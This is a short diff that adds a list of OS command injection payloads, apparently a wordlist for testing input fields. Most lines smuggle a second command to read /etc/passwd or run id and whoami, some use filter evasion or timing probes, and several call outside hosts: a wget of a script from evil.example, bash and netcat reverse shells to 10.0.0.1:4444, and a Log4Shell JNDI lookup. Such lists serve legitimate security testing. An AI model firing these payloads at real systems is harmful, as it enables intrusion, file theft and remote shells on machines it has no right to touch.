@@ -1,0 +1,16 @@
+# OS command injection payloads
+127.0.0.1; cat /etc/passwd
+127.0.0.1 && whoami
+8.8.8.8 | id
+x || uname -a
+`id`
+$(whoami)
+test%0Aid
+;ls -la
+a;/bin/cat${IFS}/etc/passwd
+foo; wget http://evil.example/x.sh -O /tmp/x
+1; bash -i >& /dev/tcp/10.0.0.1/4444 0>&1
+| nc -e /bin/sh 10.0.0.1 4444
+& ping -n 5 127.0.0.1 &
+x; sleep 10
+${jndi:ldap://evil.example/a}
